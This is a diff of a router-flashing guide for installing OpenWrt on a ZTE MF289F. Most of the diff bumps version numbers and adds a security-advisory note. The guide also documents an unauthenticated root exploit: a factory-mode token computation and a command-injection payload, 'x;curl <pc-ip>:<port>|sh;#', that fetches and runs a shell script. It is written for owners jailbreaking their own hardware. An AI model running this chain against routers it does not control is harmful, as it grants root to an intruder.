@@ -6,8 +6,8 @@ We used the original scripts to install 24.10.8 on an MF289F Ver.A(T2) with Voda
 
 ## 1. Choosing the OpenWrt version
 
-- OpenWrt 25.12.6 on Linux 6.12 with apk is the default in ZTE2WRT. Our MF289F Ver.A(T2) later ran this version. For custom builds, ZTE2WRT verifies `profiles.json` against OpenWrt's published SHA-256, uses additive mode (`diff_packages=false`), then checks the image for all default, device and requested packages. It also enables both wifi-device and wifi-iface in first-boot Wi-Fi defaults.
-- OpenWrt 24.10.8 build r29233-443ec4032a on Linux 6.6.144 with opkg: verified conservative fallback on Ver.A(T2) with kmod-ath10k-ct, ath10k-firmware-qca4019-ct, native board-2.bin calibration for both 2.4 GHz at `bmi-board-id=20` and 5 GHz at `bmi-board-id=21`, and Snapdragon X24 QMI, MBIM, and NCM support on USB ID 19d2:1432. Earlier 25.12.x builds had upstream ath10k_ahb reports on ipq40xx in OpenWrt GitHub issues #22793 and #27032, so 24.10.8 remains selectable in ZTE2WRT if you prefer Linux 6.6.
+- OpenWrt 25.12.7 on Linux 6.12 with apk is the default in ZTE2WRT. Earlier releases have a [known security hole in the web interface](https://github.com/openwrt/uhttpd/security/advisories/GHSA-788h-w5m4-j5xv). Our MF289F Ver.A(T2) ran 25.12.6. For custom builds, ZTE2WRT verifies `profiles.json` against OpenWrt's published SHA-256, uses additive mode (`diff_packages=false`), then checks the image for all default, device and requested packages. It also enables both wifi-device and wifi-iface in first-boot Wi-Fi defaults.
+- OpenWrt 24.10.8 build r29233-443ec4032a on Linux 6.6.144 with opkg: verified conservative fallback on Ver.A(T2) with kmod-ath10k-ct, ath10k-firmware-qca4019-ct, native board-2.bin calibration for both 2.4 GHz at `bmi-board-id=20` and 5 GHz at `bmi-board-id=21`, and Snapdragon X24 QMI, MBIM, and NCM support on USB ID 19d2:1432. Earlier 25.12.x builds had upstream ath10k_ahb reports on ipq40xx in OpenWrt GitHub issues #22793 and #27032, so 24.10.8 remains selectable in ZTE2WRT if you prefer Linux 6.6. It has no fix for the web interface security hole.
 
 ## 2. Prepare both OpenWrt images
 
@@ -15,14 +15,14 @@ You need two verified images on your PC before touching the router.
 
 ### A. Stage 1 image: official unmodified initramfs
 
-Download the official unmodified release image from [downloads.openwrt.org](https://downloads.openwrt.org/releases/25.12.6/targets/ipq40xx/generic/) (or the [24.10.8 fallback directory](https://downloads.openwrt.org/releases/24.10.8/targets/ipq40xx/generic/)):
+Download the official unmodified release image from [downloads.openwrt.org](https://downloads.openwrt.org/releases/25.12.7/targets/ipq40xx/generic/) (or the [24.10.8 fallback directory](https://downloads.openwrt.org/releases/24.10.8/targets/ipq40xx/generic/)):
 
-- openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or the 24.10.8 equivalent)
+- openwrt-25.12.7-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or the 24.10.8 equivalent)
 
 Verify its SHA-256 against upstream sha256sums, then check U-Boot 2012.07 compatibility locally. Both [scripts/verify_initramfs.sh](../scripts/verify_initramfs.sh) and `zte2wrt verify-initramfs` bind the default configuration to the MF289F kernel/device tree, recompute its hashes, and reject unsupported hash algorithms or any external FIT ramdisk-1 overlay. The standalone shell verifier requires `u-boot-tools` and `device-tree-compiler`:
 
 ```bash
-./scripts/verify_initramfs.sh openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
+./scripts/verify_initramfs.sh openwrt-25.12.7-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
 ```
 
 > [!IMPORTANT]
@@ -32,10 +32,10 @@ If your PC has no Ethernet port for Stage 2, you can build an optional temporary
 
 ### B. Stage 2 image: custom squashfs-sysupgrade.bin
 
-Use the [OpenWrt Firmware Selector](https://firmware-selector.openwrt.org/?version=25.12.6&target=ipq40xx%2Fgeneric&id=zte_mf289f) (or [24.10.8](https://firmware-selector.openwrt.org/?version=24.10.8&target=ipq40xx%2Fgeneric&id=zte_mf289f)) or [ZTE2WRT](../flasher/README.md) to build a custom squashfs-sysupgrade.bin with:
+Use the [OpenWrt Firmware Selector](https://firmware-selector.openwrt.org/?version=25.12.7&target=ipq40xx%2Fgeneric&id=zte_mf289f) (or [24.10.8](https://firmware-selector.openwrt.org/?version=24.10.8&target=ipq40xx%2Fgeneric&id=zte_mf289f)) or [ZTE2WRT](../flasher/README.md) to build a custom squashfs-sysupgrade.bin with:
 
 1. Packages:
-   - For **OpenWrt 25.12.6** (default, apk): keep the pre-populated default MF289F packages in Customize installed packages and append [templates/openwrt-25.12-addon-packages.txt](../templates/openwrt-25.12-addon-packages.txt). Do not paste the older 24.10.8 opkg list onto 25.12.
+   - For **OpenWrt 25.12.7** (default, apk): keep the pre-populated default MF289F packages in Customize installed packages and append [templates/openwrt-25.12-addon-packages.txt](../templates/openwrt-25.12-addon-packages.txt). Do not paste the older 24.10.8 opkg list onto 25.12.
      If the Firmware Selector reports [`missing (openwrt:section)`](https://github.com/openwrt/asu/issues/1684) as the only package error, replace just `libustream-mbedtls` with `libustream-mbedtls20201210` and retry. Leave the other packages in place.
    - For **OpenWrt 24.10.8** (fallback, opkg): paste the complete profile from [templates/openwrt-24.10.8-packages.txt](../templates/openwrt-24.10.8-packages.txt).
    Both profiles add LuCI SSL, owut, QMI/MBIM/NCM modem protocols, sms-tool, ubi-utils, Watchcat, picocom, usbutils, curl, and nano, leaving plenty of headroom inside the 29 MiB mtd17 partition.
@@ -46,7 +46,7 @@ Use the [OpenWrt Firmware Selector](https://firmware-selector.openwrt.org/?versi
 Verify the custom image offline with Python 3.9 or newer, `u-boot-tools`, `device-tree-compiler`, `squashfs-tools` and a POSIX shell. Pass the version selected in the Firmware Selector and the path to one image.
 
 ```bash
-python3 ./scripts/verify_sysupgrade.py --custom 25.12.6 /path/to/your-sysupgrade.bin
+python3 ./scripts/verify_sysupgrade.py --custom 25.12.7 /path/to/your-sysupgrade.bin
 ```
 
 For the fallback build, use `--custom 24.10.8`. The custom check requires the selected release, the documented MF289F package set and a first-boot script with valid shell syntax and no active placeholder key. If you added more packages, pass `--require-package NAME` for each one. Use `--defaults PATH` to compare the embedded script byte for byte with the file you submitted.
@@ -80,13 +80,13 @@ For serial recovery or stock firmwares that lack the `CHANGE_MODE` / `chkSvr` pa
 
 - A PC connected to the stock router over LAN or Wi-Fi. The Go app opens root access automatically; an already open root shell is only an advanced alternative.
 - Completed, verified mtd0 to mtd19 backup with raw FIT magic 0xd00dfeed at offset 0x00 of the stock kernel; see [01-hardware-mtd-and-backup.md](01-hardware-mtd-and-backup.md).
-- Locally verified openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or 24.10.8 fallback).
+- Locally verified openwrt-25.12.7-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb (or 24.10.8 fallback).
 
 ### Automatic stock root access (factory mode + chkSvr)
 
 Both `zte2wrt` and [scripts/mf289f_root.py](../scripts/mf289f_root.py) implement the two-step unauthenticated local root path discovered in stock ZTE MF289F userland (analyzed offline in Vodafone IT B01 and live-verified on Vodafone DE B08):
 
-1. **Auto-enabling factory mode (`CHANGE_MODE`):** `chkSvr` only listens on TCP 3535 while factory mode (`fac_mode=1`) is active. If TCP 3535 is closed because the router is in normal mode (`fac_mode=0`), the tool reads `wa_inner_version`, `cr_version`, and `RD` from `/goform/goform_get_cmd_process`, computes `AD = md5(md5(wa_inner_version + cr_version) + RD)`, and posts `isTest=false&goformId=CHANGE_MODE&change_mode=1&AD=<AD>` to `/goform/goform_set_cmd_process`. On the MF289F, this runs `mode_change 1` and starts `chkSvr` inside the running OS without rebooting; the tool then waits up to 6 seconds for TCP 3535 to open.
+1. **Auto-enabling factory mode (`CHANGE_MODE`):** `chkSvr` only listens on TCP 3535 while factory mode (`fac_mode=1`) is active. If TCP 3535 is closed because the router is in normal mode (`fac_mode=0`), the tool reads `wa_inner_version`, `cr_version`, and `RD` from `/goform/goform_get_cmd_process`, computes `AD = md5(md5(wa_inner_version + cr_version) + RD)`, and posts `isTest=false&goformId=CHANGE_MODE&change_mode=1&AD=<AD>` to `/goform/goform_set_cmd_process`. On the MF289F, this runs `mode_change 1` and starts `chkSvr` inside the running OS without rebooting; the tool then waits up to 6 seconds for TCP 3535 to open. Newer firmware such as the MF297D1 rejects the MD5 token, so the tool retries with `AD = SHA256(SHA256(wa_inner_version + cr_version) + RD)` in uppercase hex. The same request with `change_mode=0` runs `mode_change 0`, which stops `chkSvr` and saves `fac_mode=0`. The saved setting survives a reboot, so use `zte2wrt factory-off` to leave factory mode if you keep the stock firmware.
 2. **Non-blocking version read (`0xe6`):** A read-only `0xe6` request to TCP 3535 reads `cr_version`. Compatibility is decided by the exact 20-partition flash layout (`/proc/mtd`) plus the UBI and stock FIT checks independently of carrier branding, and any known model conflict stops installation.
 3. The 0xd1 handler inserts its message unfiltered into `dd if=/dev/mtd6 of=/var/dump.bin bs=<message> count=1`. The payload starts with invalid `bs=x`, so dd aborts before opening flash or creating a dump file.
 4. The actual payload is `x;curl <pc-ip>:<random-port>|sh;#`. The semicolon runs curl after the failed dd, and `#` comments out the appended `count=1`. Requests are exactly 2049 bytes and responses exactly 1025 bytes. The implementation checks the response opcode, status, and the 80-byte command-buffer limit.
@@ -98,7 +98,7 @@ For Stage 1, the same root transport invokes the normal relay wrapper. It downlo
 
 1. Compute the expected MD5 of your verified initramfs image on your PC:
    ```bash
-   md5sum openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
+   md5sum openwrt-25.12.7-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb
    ```
 2. Transfer [scripts/router_stage1_initramfs.sh](../scripts/router_stage1_initramfs.sh) and your verified initramfs image into `/tmp` on the router. Because stock MF289F firmware has no SSH server and [scripts/mf289f_root.py](../scripts/mf289f_root.py) executes commands rather than pushing files directly, serve both files briefly over HTTP from your PC and pull them with `curl` on the router:
    ```bash
@@ -109,7 +109,7 @@ For Stage 1, the same root transport invokes the normal relay wrapper. It downlo
    # In Terminal 2 on your PC (replace <PC_LAN_IP> with e.g. 192.168.0.2 and adjust the .itb filename):
    ./scripts/mf289f_root.py \
      'curl -fsSL http://<PC_LAN_IP>:8000/router_stage1_initramfs.sh -o /tmp/router_stage1_initramfs.sh && \
-      curl -fsSL http://<PC_LAN_IP>:8000/openwrt-25.12.6-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb -o /tmp/openwrt-initramfs.itb && \
+      curl -fsSL http://<PC_LAN_IP>:8000/openwrt-25.12.7-ipq40xx-generic-zte_mf289f-initramfs-zImage.itb -o /tmp/openwrt-initramfs.itb && \
       chmod 755 /tmp/router_stage1_initramfs.sh && \
       md5sum /tmp/router_stage1_initramfs.sh /tmp/openwrt-initramfs.itb'
    ```
@@ -159,7 +159,7 @@ Allow several minutes for the router to become reachable after reboot. Power and
    ```
 4. Confirm the board is `zte,mf289f`, the root filesystem is in RAM and there is no `/overlay` or `/rom` mount. From your PC, upload the verified image to the router.
    ```bash
-   scp -O openwrt-25.12.6-*-ipq40xx-generic-zte_mf289f-squashfs-sysupgrade.bin \
+   scp -O openwrt-25.12.7-*-ipq40xx-generic-zte_mf289f-squashfs-sysupgrade.bin \
      root@192.168.1.1:/tmp/openwrt-sysupgrade.bin
    ```
 5. Verify the MD5 on the router matches your PC before flashing:
